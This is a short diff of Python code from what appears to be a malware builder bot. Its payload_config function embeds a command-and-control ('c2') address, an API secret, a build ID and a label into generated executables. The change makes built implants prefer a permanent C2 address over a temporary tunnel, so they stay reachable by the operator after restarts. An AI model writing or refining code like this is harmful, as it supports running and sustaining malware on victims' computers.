@@ -29,12 +29,12 @@ def human_size(size: int) -> str:
 
 
 def payload_config(settings: Settings, build_id: str, label: str) -> dict[str, str]:
-    # A tunnel started from inside the bot (/tunnel) outranks the static URL:
-    # on a host without an inbound port it is the only reachable address.
-    from bot.services import tunnel
+    # A permanent address outranks the live tunnel: an exe cannot be told a new
+    # address later, so the one that survives a restart is the one to bake in.
+    from bot.services import netcheck
 
     return {
-        "c2": tunnel.current_url() or settings.c2_public_url,
+        "c2": netcheck.preferred(settings),
         "api": settings.api_secret,
         "build": build_id,
         "label": label,
